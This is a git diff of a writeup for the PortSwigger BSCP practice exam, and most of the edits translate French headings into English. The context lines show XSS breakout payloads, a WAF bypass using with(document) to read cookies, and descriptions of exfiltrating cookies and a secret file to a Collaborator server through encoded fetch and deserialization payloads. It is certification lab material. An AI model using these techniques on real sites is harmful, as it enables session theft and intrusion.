@@ -23,7 +23,7 @@ layout:
 ---
 # BSCP Practice Exam 1 Writeup
 
-{% embed url="https://portswigger.net/web-security/certification/practice-exam#ready-to-take-a-practice-exam" %}
+{% embed URL="https://portswigger.net/web-security/certification/practice-exam#ready-to-take-a-practice-exam" %}
 
 ## Stage 1: Initial Access (Cross-Site Scripting - XSS)
 
@@ -41,7 +41,7 @@ var searchResultsObj = {"results":[],"searchTerm":"test"}
 "};alert(1);//
 ```
 
-#### 2. Bypass Du WAF & Exfiltration
+#### 2. WAF Bypass and Exfiltration
 
 Direct use of `document.cookie` triggers the WAF ("Potentially dangerous search term"). To circumvent this, hexadecimal/unicode encoding or `with` function is used.
 
@@ -53,7 +53,7 @@ Payload de test (Bypass) :
 "};with(document)alert(cookie);//
 ```
 
-Payload final (Exfiltration via Collaborator) :
+Final payload (exfiltration via Collaborator):
 
 * We use `eval(atob(...))` to hide the `fetch` request to our exploit server.
 
@@ -119,7 +119,7 @@ The application uses a vulnerable library (CommonsCollections). After testing th
 
 <figure><img src="../.gitbook/assets/image (3136).png" alt=""><figcaption></figcaption></figure>
 
-#### 3. Payload D'exfiltration
+#### 3. Exfiltration Payload
 
 We generate a payload to send the content of the `/home/carlos/secret` file to our Collaborator server via a POST request:
 
